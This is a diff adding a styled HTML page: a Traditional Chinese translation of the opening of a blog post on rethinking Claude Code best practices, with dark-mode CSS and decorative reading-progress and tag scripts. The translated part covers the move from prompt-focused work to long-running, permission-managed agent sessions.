[fill="rgba(29,111,184,0.16)" i]{fill:rgba(111,177,236,.2)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.16)" i]{stroke:rgba(111,177,236,.2)}:root[data-theme="dark"] svg [fill="#f5f8fb" i]{fill:#1a1813}:root[data-theme="dark"] svg [stroke="#f5f8fb" i]{stroke:#1a1813}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.2)" i]{fill:rgba(111,177,236,.24)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.2)" i]{stroke:rgba(111,177,236,.24)}:root[data-theme="dark"] svg [fill="#e8f0f8" i]{fill:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [stroke="#e8f0f8" i]{stroke:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [fill="#e4e7ec" i]{fill:#2c2921}:root[data-theme="dark"] svg [stroke="#e4e7ec" i]{stroke:#2c2921}:root[data-theme="dark"] svg [fill="#9aa8bd" i]{fill:#5f6878}:root[data-theme="dark"] svg [stroke="#9aa8bd" i]{stroke:#5f6878}:root[data-theme="dark"] svg [fill="#b9b2a6" i]{fill:#5a5446}:root[data-theme="dark"] svg [stroke="#b9b2a6" i]{stroke:#5a5446}:root[data-theme="dark"] svg [fill="#d5d9e0" i]{fill:#3a362d}:root[data-theme="dark"] svg [stroke="#d5d9e0" i]{stroke:#3a362d}:root[data-theme="dark"] svg [fill="#8d99ae" i]{fill:#7a7466}:root[data-theme="dark"] svg [stroke="#8d99ae" i]{stroke:#7a7466}:root[data-theme="dark"] svg [fill="#e8f1f9" i]{fill:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [stroke="#e8f1f9" i]{stroke:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [fill="#eceff3" i]{fill:#2c2921}:root[data-theme="dark"] svg [stroke="#eceff3" i]{stroke:#2c2921}:root[data-theme="dark"] svg [fill="#d5dbe3" i]{fill:#3a362d}:root[data-theme="dark"] svg [stroke="#d5dbe3" i]{stroke:#3a362d}:root[data-theme="dark"] svg [fill="#b9c3d3" i]{fill:#4a4d55}:root[data-theme="dark"] svg [stroke="#b9c3d3" i]{stroke:#4a4d55}:root[data-theme="dark"] svg [fill="#9fb0c8" i]{fill:#5f6878}:root[data-theme="dark"] svg [stroke="#9fb0c8" i]{stroke:#5f6878}:root[data-theme="dark"] svg [fill="#8a93a6" i]{fill:#6f7686}:root[data-theme="dark"] svg [stroke="#8a93a6" i]{stroke:#6f7686}:root[data-theme="dark"] svg [fill="#8a97ad" i]{fill:#6f7686}:root[data-theme="dark"] svg [stroke="#8a97ad" i]{stroke:#6f7686}:root[data-theme="dark"] svg [fill="#6b7790" i]{fill:#9a9384}:root[data-theme="dark"] svg [stroke="#6b7790" i]{stroke:#9a9384}:root[data-theme="dark"] svg [fill="rgba(45,49,66,0.25)" i]{fill:rgba(236,230,216,.22)}:root[data-theme="dark"] svg [stroke="rgba(45,49,66,0.25)" i]{stroke:rgba(236,230,216,.22)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.18)" i]{fill:rgba(111,177,236,.24)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.18)" i]{stroke:rgba(111,177,236,.24)}:root[data-theme="dark"] svg [fill="#aab4c3" i]{fill:rgba(236,230,216,.30)}:root[data-theme="dark"] svg [stroke="#aab4c3" i]{stroke:rgba(236,230,216,.30)}:root[data-theme="dark"] svg [fill="#cfd6df" i]{fill:rgba(236,230,216,.22)}:root[data-theme="dark"] svg [stroke="#cfd6df" i]{stroke:rgba(236,230,216,.22)}:root[data-theme="dark"] svg [fill="#fafbfc" i]{fill:#1a1813}:root[data-theme="dark"] svg [stroke="#fafbfc" i]{stroke:#1a1813}:root[data-theme="dark"] svg [fill="#1a1a1a" i]{fill:#ece6d8}:root[data-theme="dark"] svg [stroke="#1a1a1a" i]{stroke:#ece6d8}:root[data-theme="dark"] svg [fill="#f0f2f5" i]{fill:#2c2921}:root[data-theme="dark"] svg [stroke="#f0f2f5" i]{stroke:#2c2921}:root[data-theme="dark"] svg [fill="#f3f8fc" i]{fill:#1c242b}:root[data-theme="dark"] svg [stroke="#f3f8fc" i]{stroke:#1c242b}:root[data-theme="dark"] svg [fill="#e8f2fc" i]{fill:#1f2a33}:root[data-theme="dark"] svg [stroke="#e8f2fc" i]{stroke:#1f2a33}:root[data-theme="dark"] svg [fill="#1d3a5c" i]{fill:#b9d4ee}:root[data-theme="dark"] svg [stroke="#1d3a5c" i]{stroke:#b9d4ee}:root[data-theme="dark"] svg [fill="#7da9d6" i]{fill:#7db4e6}:root[data-theme="dark"] svg [stroke="#7da9d6" i]{stroke:#7db4e6}:root[data-theme="dark"] svg [fill="#9fb0c3" i]{fill:#5d6b7a}:root[data-theme="dark"] svg [stroke="#9fb0c3" i]{stroke:#5d6b7a}:root[data-theme="dark"] svg [fill="#e3e8ef" i]{fill:rgba(236,230,216,.10)}:root[data-theme="dark"] svg [stroke="#e3e8ef" i]{stroke:rgba(236,230,216,.10)}:root[data-theme="dark"] svg [fill="rgba(45,49,66,0.15)" i]{fill:rgba(236,230,216,.14)}:root[data-theme="dark"] svg [stroke="rgba(45,49,66,0.15)" i]{stroke:rgba(236,230,216,.14)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.25)" i]{fill:rgba(111,177,236,.30)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.25)" i]{stroke:rgba(111,177,236,.30)}:root[data-theme="dark"] svg [fill="#5b88a9" i]{fill:#8db4d4}:root[data-theme="dark"] svg [stroke="#5b88a9" i]{stroke:#8db4d4}:root[data-theme="dark"] svg [fill="#ffb86b" i]{fill:#d9a066}:root[data-theme="dark"] svg [stroke="#ffb86b" i]{stroke:#d9a066}:root[data-theme="dark"] svg [fill="#777" i]{fill:#8a8373}:root[data-theme="dark"] svg [stroke="#777" i]{stroke:#8a8373}:root[data-theme="dark"] svg [fill="#9ec3e6" i]{fill:#3d5a75}:root[data-theme="dark"] svg [stroke="#9ec3e6" i]{stroke:#3d5a75}:root[data-theme="dark"] svg [fill="#d5dae1" i]{fill:rgba(236,230,216,.18)}:root[data-theme="dark"] svg [stroke="#d5dae1" i]{stroke:rgba(236,230,216,.18)}:root[data-theme="dark"] svg [fill="rgba(255,255,255,0.6)" i]{fill:rgba(30,28,24,.6)}:root[data-theme="dark"] svg [stroke="rgba(255,255,255,0.6)" i]{stroke:rgba(30,28,24,.6)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.05)" i]{fill:rgba(111,177,236,.08)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.05)" i]{stroke:rgba(111,177,236,.08)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.12)" i]{fill:rgba(111,177,236,.18)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.12)" i]{stroke:rgba(111,177,236,.18)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.22)" i]{fill:rgba(111,177,236,.28)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.22)" i]{stroke:rgba(111,177,236,.28)}:root[data-theme="dark"] svg [fill="rgba(29,111,184,0.42)" i]{fill:rgba(111,177,236,.45)}:root[data-theme="dark"] svg [stroke="rgba(29,111,184,0.42)" i]{stroke:rgba(111,177,236,.45)}:root[data-theme="dark"] svg [fill="rgba(45,49,66,0.3)" i]{fill:rgba(236,230,216,.25)}:root[data-theme="dark"] svg [stroke="rgba(45,49,66,0.3)" i]{stroke:rgba(236,230,216,.25)}:root[data-theme="dark"] svg [fill="rgba(45,49,66,0.08)" i]{fill:rgba(236,230,216,.06)}:root[data-theme="dark"] svg [stroke="rgba(45,49,66,0.08)" i]{stroke:rgba(236,230,216,.06)}:root[data-theme="dark"] svg [fill="#161615" i]{fill:rgba(236,230,216,.4)}:root[data-theme="dark"] svg [stroke="#161615" i]{stroke:rgba(236,230,216,.4)}:root[data-theme="dark"] svg [fill="#c9d3de" i]{fill:#5a5446}:root[data-theme="dark"] svg [stroke="#c9d3de" i]{stroke:#5a5446}:root[data-theme="dark"] svg [fill="#e8f1fa" i]{fill:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [stroke="#e8f1fa" i]{stroke:rgba(111,177,236,.16)}:root[data-theme="dark"] svg [fill="#2e7d4f" i]{fill:#5fbf80}:root[data-theme="dark"] svg [stroke="#2e7d4f" i]{stroke:#5fbf80}:root[data-theme="dark"] svg [fill="#b23b3b" i]{fill:#ff7a63}:root[data-theme="dark"] svg [stroke="#b23b3b" i]{stroke:#ff7a63}
+
+/* ── milo 分頁置頂縮小（收件匣同步自動加入，請勿手改） ── */
+.tabs.stuck{padding:6px 0}
+.tabs.stuck label,.tabs.stuck a{font-size:0;padding:8px;min-height:0;border-radius:8px}
+.tabs.stuck label .s,.tabs.stuck a .s{font-size:13.5px;font-weight:600;opacity:1;letter-spacing:.02em;line-height:1.3}
+
+/* ── milo 閱讀進度條（收件匣同步自動加入，請勿手改） ── */
+#milo-rp{position:fixed;top:0;left:0;right:0;height:5px;z-index:50;pointer-events:none;background:rgba(255,140,90,.14)}
+#milo-rp .fill{position:relative;height:100%;width:0;filter:drop-shadow(0 0 4px rgba(255,120,70,.45))}
+#milo-rp .body{position:absolute;top:0;bottom:0;left:0;right:-4px;background:linear-gradient(90deg,#ff5f6d,#ff8a4c,#ffc23d,#ff8a4c,#ff5f6d);background-size:200% 100%;animation:milo-rp-flow 3s linear infinite;-webkit-mask-image:linear-gradient(90deg,#000 0,#000 calc(100% - 22px),rgba(0,0,0,.7) calc(100% - 14px),rgba(0,0,0,.3) calc(100% - 8px),transparent calc(100% - 4px)),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%);mask-image:linear-gradient(90deg,#000 0,#000 calc(100% - 22px),rgba(0,0,0,.7) calc(100% - 14px),rgba(0,0,0,.3) calc(100% - 8px),transparent calc(100% - 4px)),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%),linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%);-webkit-mask-repeat:no-repeat;mask-repeat:no-repeat;-webkit-mask-position:0 0,right 6px top 0px,right 9px top 1px,right 3px top 2px,right 10px top 3px,right 7px top 4px;mask-position:0 0,right 6px top 0px,right 9px top 1px,right 3px top 2px,right 10px top 3px,right 7px top 4px;-webkit-mask-size:100% 100%,12px 1px,9px 1px,15px 1px,8px 1px,11px 1px;mask-size:100% 100%,12px 1px,9px 1px,15px 1px,8px 1px,11px 1px}
+#milo-rp .body::after{content:"";position:absolute;top:0;right:0;width:72px;height:100%;background:linear-gradient(90deg,rgba(255,244,214,0),rgba(255,244,214,.85) 60%,rgba(255,244,214,.85));opacity:.4;transition:opacity .3s}
+#milo-rp.moving .body::after{opacity:1}
+@keyframes milo-rp-flow{to{background-position:-200% 0}}
+#milo-rp .tick{position:absolute;top:0;width:2px;height:100%;background:rgba(255,255,255,.85);transition:background .4s,box-shadow .4s}
+#milo-rp .tick.lit{background:#fff6d8;box-shadow:0 0 5px 1px rgba(255,196,80,.95)}
+#milo-rp .sweep{position:absolute;top:0;left:0;width:140px;height:100%;background:linear-gradient(90deg,rgba(255,240,200,0),rgba(255,236,170,.75) 40%,#fff 55%,rgba(255,236,170,.75) 70%,rgba(255,240,200,0));opacity:0;z-index:1}
+#milo-rp .fill{transition:filter .4s}
+#milo-rp.charging .fill{filter:drop-shadow(0 0 12px rgba(255,170,50,1)) drop-shadow(0 0 3px rgba(255,245,210,1))}
+#milo-rp-aura{position:fixed;left:0;right:0;top:0;height:90px;z-index:48;pointer-events:none;background:linear-gradient(180deg,rgba(255,186,80,.42),rgba(255,186,80,.12) 45%,rgba(255,186,80,0));opacity:0}
+#milo-rp.charged .body{animation:milo-rp-flow 3s linear infinite,milo-rp-charged 1.2s ease-out 1}
+@keyframes milo-rp-charged{0%{filter:brightness(1)}15%{filter:brightness(2) saturate(1.3)}40%{filter:brightness(1.5) saturate(1.15)}100%{filter:brightness(1)}}
+#milo-rp.charged .tick.lit{animation:milo-rp-twinkle 1.2s ease-out 1}
+@keyframes milo-rp-twinkle{20%{box-shadow:0 0 14px 5px rgba(255,210,100,1);background:#fff}50%{box-shadow:0 0 8px 2px rgba(255,210,100,.9)}}
+#milo-rp .body::before{content:"";position:absolute;inset:0;background:linear-gradient(90deg,#ffc23d,#ffd86b);opacity:0;transition:opacity .6s ease}
+#milo-rp.done .body::before{opacity:1}
+#milo-rp.done .body{animation:milo-rp-flow 3s linear infinite,milo-rp-done 1.2s ease-out 1}
+#milo-rp.done .body::after{opacity:0}
+@keyframes milo-rp-done{30%{filter:brightness(1.35)}100%{filter:brightness(1)}}
+#milo-rp-toast{position:fixed;top:12px;left:50%;transform:translate(-50%,-8px);z-index:51;font:600 13px/20px 'Saira','PingFang TC',sans-serif;letter-spacing:.5px;color:#7a3b00;background:#fff3d6;border:1px solid #ffd27a;border-radius:999px;padding:4px 14px;box-shadow:0 4px 14px rgba(255,150,50,.25);opacity:0;transition:opacity .35s,transform .35s;pointer-events:none;white-space:nowrap}
+#milo-rp-toast.show{opacity:1;transform:translate(-50%,0)}
+@media (prefers-color-scheme:dark){:root:not([data-theme=light]) #milo-rp-toast{color:#ffe2ad;background:#3a2a12;border-color:#7a5520}}
+:root[data-theme=dark] #milo-rp-toast{color:#ffe2ad;background:#3a2a12;border-color:#7a5520}
+@media (prefers-reduced-motion:reduce){#milo-rp .body{animation:none}#milo-rp-toast{transition:none}}
+#milo-rp-confetti{position:fixed;inset:0;z-index:49;pointer-events:none;overflow:hidden}
+#milo-rp-confetti i{position:absolute;top:-14px;border-radius:1px;will-change:transform,opacity}
+#milo-rp-spark{position:fixed;left:0;top:0;width:0;height:0;z-index:52;pointer-events:none}
+#milo-rp-spark b{position:absolute;left:0;top:0;font:400 10px/1 sans-serif;margin:-5px 0 0 -5px;text-shadow:0 0 6px rgba(255,190,80,.9);will-change:transform,opacity}
+@media print{#milo-rp,#milo-rp-toast,#milo-rp-confetti,#milo-rp-spark,#milo-rp-aura{display:none}}
+
+/* ── milo 文章標籤（收件匣同步自動加入，請勿手改） ── */
+.milo-tags{display:flex;flex-wrap:wrap;gap:6px;margin:12px 0 4px}
+.milo-tags a{font-size:12px;line-height:20px;letter-spacing:.5px;padding:2px 10px;border-radius:999px;background:rgba(127,127,127,.12);color:inherit;text-decoration:none;opacity:.8;transition:opacity .2s,background .2s}
+.milo-tags a::before{content:"#";margin-right:2px;opacity:.55}
+.milo-tags a:hover,.milo-tags a:focus-visible{opacity:1;background:rgba(255,138,76,.18)}
+@media print{.milo-tags{display:none}}
+</style>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Saira:wght@300;400;600;700&display=swap" rel="stylesheet"><script>/* milo 暗色模式：跟隨導覽頁的明暗切換 */(function(){var r=document.documentElement;function a(){try{var t=JSON.parse(localStorage.getItem("cab:theme"));if(t==="dark"||t==="light")r.dataset.theme=t;else delete r.dataset.theme}catch(e){}}a();addEventListener("storage",function(e){if(e.key==="cab:theme")a()})})();</script><script>/* milo 分頁置頂縮小 */(function(){function init(){var t=document.querySelector(".tabs");if(!t||!("IntersectionObserver" in window))return;var s=document.createElement("div");s.setAttribute("aria-hidden","true");s.style.cssText="height:1px;margin-top:-1px";t.parentNode.insertBefore(s,t);var base=parseFloat(getComputedStyle(t).marginBottom)||0;function nx(){var p=t.nextElementSibling;while(p&&!p.offsetHeight)p=p.nextElementSibling;return p}function set(on){if(on===t.classList.contains("stuck"))return;var n=nx(),Y=function(){return n.getBoundingClientRect().top+window.pageYOffset},a=n?Y():0;t.classList.toggle("stuck",on);t.style.marginBottom="";if(!on||!n)return;var m=base;for(var i=0;i<3;i++){var d=a-Y();if(Math.abs(d)<.5)break;m+=d;t.style.marginBottom=m+"px"}}new IntersectionObserver(function(e){var r=e[0];set(!r.isIntersecting&&r.boundingClientRect.top<0)}).observe(s);document.querySelectorAll("input.tab-r").forEach(function(r){r.addEventListener("change",function(){if(!t.classList.contains("stuck"))return;var p=nx();if(p)window.scrollTo(0,p.getBoundingClientRect().top+window.pageYOffset-t.offsetHeight-base)})})}if(document.readyState==="loading")document.addEventListener("DOMContentLoaded",init);else init()})();</script><script>/* milo 閱讀進度條 */(function(){function init(){var bar=document.createElement("div");bar.id="milo-rp";bar.innerHTML='<div class="fill"><i class="body"><i class="sweep"></i></i></div>';var toast=document.createElement("div");toast.id="milo-rp-toast";document.body.appendChild(bar);document.body.appendChild(toast);var fill=bar.firstChild,done=false,half=false,last=-1,raf=0,mt=0,tt=0,TK=[],lit={};function say(s){toast.textContent=s;toast.classList.add("show");clearTimeout(tt);tt=setTimeout(function(){toast.classList.remove("show")},2200)}var BD=fill.firstChild,RW=[12,9,15,8,11],S=18,EXT=4,ph=0,lt=0,cf=0,RM=window.matchMedia&&matchMedia("(prefers-reduced-motion: reduce)").matches;var ST="linear-gradient(90deg,transparent,#000 30%,rgba(0,0,0,.3) 58%,transparent 85%)";function shape(){var k=Math.max(0,Math.min(1,(1-cf)/.04));if(k<=0){BD.style.right="0";BD.style.webkitMaskImage=BD.style.maskImage="none";return}var s=S*k,x=EXT*k,img="linear-gradient(90deg,#000 0,#000 calc(100% - "+(s+4*k)+"px),rgba(0,0,0,.7) calc(100% - "+(s-4*k)+"px),rgba(0,0,0,.3) calc(100% - "+(x+4*k)+"px),transparent calc(100% - "+x+"px))",sz="100% 100%",ps="0 0";for(var i=0;i<5;i++){var w=Math.max(0,Math.min(s,(RW[i]+3*Math.sin(ph+i*1.2))*k));img+=","+ST;sz+=","+w.toFixed(1)+"px 1px";ps+=",right "+(s-w).toFixed(1)+"px top "+i+"px"}BD.style.right=(-x)+"px";BD.style.webkitMaskImage=BD.style.maskImage=img;BD.style.webkitMaskSize=BD.style.maskSize=sz;BD.style.webkitMaskPosition=BD.style.maskPosition=ps}function wave(ts){var dt=lt?Math.min(.1,(ts-lt)/1000):0;lt=ts;if(!document.hidden){ph+=dt*2*Math.PI/(bar.classList.contains("moving")?.8:1.8);shape()}requestAnimationFrame(wave)}if(!RM)requestAnimationFrame(wave);function confetti(){if(RM||!document.body.animate)return;var c=document.createElement("div");c.id="milo-rp-confetti";document.body.appendChild(c);var C=["#ff6f61","#ff9a4c","#ffc23d","#ffe0a3","#ff8a7a"],H=innerHeight,W=innerWidth,n=W<600?40:64;for(var i=0;i<n;i++){var e=document.createElement("i"),lg=Math.random()<.25,w=lg?3:4+Math.random()*3,h=lg?14+Math.random()*8:8+Math.random()*6,x=Math.random()*W,dx=(Math.random()-.5)*160,r=Math.random()*360,sp=(Math.random()<.5?-1:1)*(180+Math.random()*360);e.style.cssText="left:"+x+"px;width:"+w+"px;height:"+h+"px;background:"+C[i%C.length];c.appendChild(e);e.animate([{transform:"translate(0,0) rotate("+r+"deg) rotateX(0deg)",opacity:0},{opacity:1,offset:.08},{transform:"translate("+dx*.6+"px,"+H*.55+"px) rotate("+(r+sp*.6)+"deg) rotateX(360deg)",opacity:1,offset:.55},{transform:"translate("+dx+"px,"+H*1.02+"px) rotate("+(r+sp)+"deg) rotateX(540deg)",opacity:0}],{duration:2600+Math.random()*1400,delay:(i%2?500:0)+Math.random()*500,easing:"cubic-bezier(.25,.6,.45,1)",fill:"forwards"})}setTimeout(function(){c.remove()},5400)}function spark(n,m){n=n||8;m=m||1;if(RM||!document.body.animate)return;var r=fill.getBoundingClientRect(),x=Math.max(16,Math.min(innerWidth-16,r.right)),c=document.createElement("div");c.id="milo-rp-spark";c.style.left=x+"px";c.style.top="3px";document.body.appendChild(c);var C=["#ffc23d","#ffe0a3","#ff9a4c","#fff3d6"];for(var i=0;i<n;i++){var e=document.createElement("b"),a=(15+i*150/(n-1)+(Math.random()-.5)*14)*Math.PI/180,d=(34+Math.random()*40)*m,s=(.7+Math.random()*.7)*m;e.textContent="✦";e.style.color=C[i%C.length];e.style.fontSize=(8+Math.random()*6)+"px";c.appendChild(e);e.animate([{transform:"translate(0,0) scale(.2) rotate(0deg)",opacity:0},{transform:"translate("+Math.cos(a)*d*.55+"px,"+Math.sin(a)*d*.55+"px) scale("+s+") rotate(45deg)",opacity:1,offset:.35},{transform:"translate("+Math.cos(a)*d+"px,"+(Math.sin(a)*d+8)+"px) scale("+s*.5+") rotate(90deg)",opacity:0}],{duration:(900+Math.random()*400)*(m<1?.75:1),delay:Math.random()*120,easing:"cubic-bezier(.2,.7,.3,1)",fill:"forwards"})}setTimeout(function(){c.remove()},1800)}function sweep(){var sw=BD.firstChild,w=BD.getBoundingClientRect().width;if(RM||!sw.animate){say("過半了，繼續加油 ✦");return}bar.classList.add("charging");var K=[{transform:"translateX(-140px)",opacity:0},{opacity:1,offset:.12},{opacity:1,offset:.88},{transform:"translateX("+(w-60)+"px)",opacity:0}];sw.animate(K,{duration:1300,easing:"cubic-bezier(.5,0,.2,1)"});var s2=sw.cloneNode();BD.appendChild(s2);s2.animate(K,{duration:1300,delay:220,easing:"cubic-bezier(.5,0,.2,1)"});setTimeout(function(){s2.remove()},1700);var au=document.createElement("div");au.id="milo-rp-aura";document.body.appendChild(au);au.animate([{opacity:0},{opacity:.45,offset:.5},{opacity:.45,offset:.72},{opacity:1,offset:.8},{opacity:0}],{duration:2700,easing:"ease-out",fill:"forwards"});setTimeout(function(){au.remove()},2800);setTimeout(function(){bar.classList.remove("charging");bar.classList.add("charged");say("過半了，繼續加油 ✦");setTimeout(function(){bar.classList.remove("charged")},1250)},1350)}function panel(){var ps=document.querySelectorAll('[id^="panel-"]');for(var i=0;i<ps.length;i++){if(ps[i].offsetParent!==null)return ps[i]}return document.querySelector("main")||document.body}function len(p){var top=p.getBoundingClientRect().top+scrollY,end=document.documentElement.scrollHeight-innerHeight-top;return Math.max(1,Math.min(p.offsetHeight-innerHeight*.6,end))}function ticks(){TK=[];var old=bar.querySelectorAll(".tick");for(var i=0;i<old.length;i++)old[i].remove();var p=panel(),top=p.getBoundingClientRect().top+scrollY,L=len(p),hs=p.querySelectorAll("h2");for(var j=0;j<hs.length;j++){var f=(hs[j].getBoundingClientRect().top+scrollY-top)/L;if(f>.02&&f<.98){var t=document.createElement("i");t.className="tick"+(lit[TK.length]?" lit":"");t.style.left=(f*100)+"%";bar.appendChild(t);TK.push({f:f,el:t})}}}function upd(){raf=0;var p=panel(),f=Math.min(1,Math.max(0,-p.getBoundingClientRect().top/len(p)));fill.style.width=(f*100)+"%";cf=f;if(RM)shape();if(last>=0&&last<.5&&f>=.5&&f<.995&&!half){half=true;sweep()}if(f<.45)half=false;if(last>=0)for(var q=0;q<TK.length;q++){var tf=TK[q].f;if(!lit[q]&&last<tf&&f>=tf){lit[q]=1;TK[q].el.classList.add("lit");if(Math.abs(tf-.5)>.04&&f<.98)spark(5,.7)}}if(f>=.995&&!done){done=true;bar.classList.add("done");say("讀完了，辛苦了 ✦");confetti()}else if(f<.97&&done){done=false;bar.classList.remove("done")}last=f}function req(){if(!raf)raf=requestAnimationFrame(upd)}addEventListener("scroll",function(){req();bar.classList.add("moving");clearTimeout(mt);mt=setTimeout(function(){bar.classList.remove("moving")},500)},{passive:true});addEventListener("resize",function(){ticks();req()});addEventListener("load",function(){ticks();req()});var rs=document.querySelectorAll(".tab-r");for(var k=0;k<rs.length;k++)rs[k].addEventListener("change",function(){done=false;half=false;last=-1;lit={};bar.classList.remove("done");setTimeout(function(){ticks();upd()},50)});ticks();upd()}if(document.readyState==="loading")document.addEventListener("DOMContentLoaded",init);else init()})();</script><script>/* milo 文章標籤 */(function(){function go(){var m=document.querySelector('meta[name="keywords"]');if(!m||document.querySelector(".milo-tags"))return;var skip={"原文學習":1,"影片學習":1},tags=m.content.split(/[,，]/).map(function(s){return s.trim()}).filter(function(t){return t&&!skip[t]});if(!tags.length)return;var nav=document.createElement("nav");nav.className="milo-tags";nav.setAttribute("aria-label","標籤");function host(){try{var p=window.parent;if(p!==window&&p.location.origin===location.origin&&p.document.getElementById("q"))return p}catch(e){}return null}tags.forEach(function(t){var a=document.createElement("a");a.href="../?q="+encodeURIComponent(t);a.textContent=t;a.addEventListener("click",function(e){var p=host();if(p){e.preventDefault();p.postMessage({milo:"tag",q:t},location.origin)}});nav.appendChild(a)});var at=document.querySelector(".meta")||document.querySelector("h1");if(at)at.parentNode.insertBefore(nav,at.nextSibling)}if(document.readyState==="loading")document.addEventListener("DOMContentLoaded",go);else go()})();</script></head>
+<body>
+<main>
+<p class="eyebrow page-kicker">原文學習 · Lydia Hallie</p><h1>重新思考 Claude Code 最佳實踐</h1>
+<p class="en-title">原文標題：Rethinking Claude Code best practices</p>
+<div class="meta">
+<p><strong>作者：</strong>Lydia Hallie（claude.dev Blog）</p>
+<p><strong>原文：</strong><a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">https://claude.dev/blog/rethinking-claude-code-best-practices/</a></p>
+<p><strong>日期：</strong>2026-12-16</p>
+<p><strong>備註：</strong>原文為英文。原文中的 12 段動畫影片，各以四格關鍵畫面拼圖代替，並附圖中文字的繁中說明。繁體中文翻譯，僅供個人閱讀。</p>
+</div>
+<input type="radio" name="tab" id="r-tl" class="tab-r" checked>
+<input type="radio" name="tab" id="r-tk" class="tab-r">
+<nav class="tabs">
+<label for="r-tl" class="tl">原文翻譯<span class="s">Translation</span></label>
+<label for="r-tk" class="tk">學習重點<span class="s">Takeaways</span></label>
+</nav>
+<section class="panel" id="panel-translation" role="tabpanel">
+<figure><img decoding="async" src="img/claude-rethinking-best-practices/80cf85b6d8c0.webp" width="1200" height="630" alt="文章封面：黑底上的橘色像素風吉祥物，分類標籤 Playbooks，標題 Rethinking Claude Code best practices"><figcaption>封面圖（圖中文字原為英文）：Playbooks＝操作指南（分類）；Rethinking Claude Code best practices＝重新思考 Claude Code 最佳實踐。</figcaption></figure>
+
+<p class="lead">我們對 Claude Code 的最佳實踐（best practices），今年有了很大的轉變。以前的重點在<a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">提示詞（prompt）</a>：你要確保自己用正確的方式對模型下提示詞（prompt），並給它足夠的脈絡（context）來工作。</p>
+
+<p>現在的重點則更多在<a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">你的設定（setup）</a>。模型已經非常擅長理解我們的意圖，也能一次連續執行好幾個小時，所以現在你要確保的是：長時間執行的工作階段（session）能以安全的方式運行，而且最後得到的是通過你自己驗證（verification）的高品質程式碼。</p>
+
+<p>這篇文章是寫給你<em>和</em> Claude 雙方的。你可以直接把它貼進你的工作階段（session）（裡面有可以直接複製的範例提示詞（prompt），<a href="#give-claude-a-bigger-task">文末還有一個</a>能把這一切都設定好！），但我也很希望你花點時間讀一讀。這裡很多做法取決於你自己的專案和目標，所以知道每個部分為什麼存在，真的很有幫助。</p>
+
+<p>今年稍早，工作階段（session）看起來大致是這樣：</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/bfab51b571be.webp" width="1600" height="994" alt="動畫關鍵畫面拼圖：今年稍早的工作階段，任務是修復失敗的 auth.test.ts，途中由人逐一允許或拒絕 Claude 的編輯與指令"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：Early 2026: we'd give Claude a pretty small task＝2026 年初：我們會交給 Claude 一個相當小的任務；and allow or deny its edits and commands along the way＝並沿途允許或拒絕它的編輯與指令；auth.test.ts is failing, can you fix it?＝auth.test.ts 失敗了，你可以修好它嗎？；Allow Claude to edit auth.ts?＝允許 Claude 編輯 auth.ts 嗎？；Allow Claude to run this command?＝允許 Claude 執行這個指令嗎？；Deny／Always allow／Allow once＝拒絕／一律允許／允許一次。</figcaption></figure>
+
+<p>我們會用 Opus 4.5 這樣的模型。它在當時是很棒的模型，但和今天相比，它會早很多就停下來。它會以較小的段落執行，所以我們得一直提醒它「繼續」，糾正它、提醒它做事，並在 CLAUDE.md 檔案裡加上 IMPORTANT 之類的字眼。</p>
+
+<p>而且今年年初還沒有自動模式（auto mode），所以我們幾乎每一個工具呼叫（tool call）（例如 <code>Edit</code> 或 <code>Bash</code>）都要手動核准。或者，你可能採取了風險較高的做法，使用 <code>--dangerously-skip-permissions</code>。不管怎樣，我們開發者都非常「在迴圈中」（in the loop）：我們通常知道 Claude 在做什麼，因為我們一邊寫指令，一邊核准每一個步驟（或兩者皆有）。</p>
+
+<p>但隨著這些模型越來越能承擔更大的任務，我們的工作階段（session）也跟著改變了。今天，Claude Code 團隊裡的許多人都同時執行很多個工作階段（session），例如透過 <a href="https://code.claude.com/docs/en/claude-projects">Projects</a> 或 <a href="https://claude.com/product/tag">Claude Tag</a>。其中有些<a href="https://claude.dev/blog/claude-code-in-the-cloud/">在雲端</a>執行好幾個小時，一路自行驗證結果，我們甚至讓工作階段（session）去協調（orchestrate）其他工作階段（session）。</p>
+
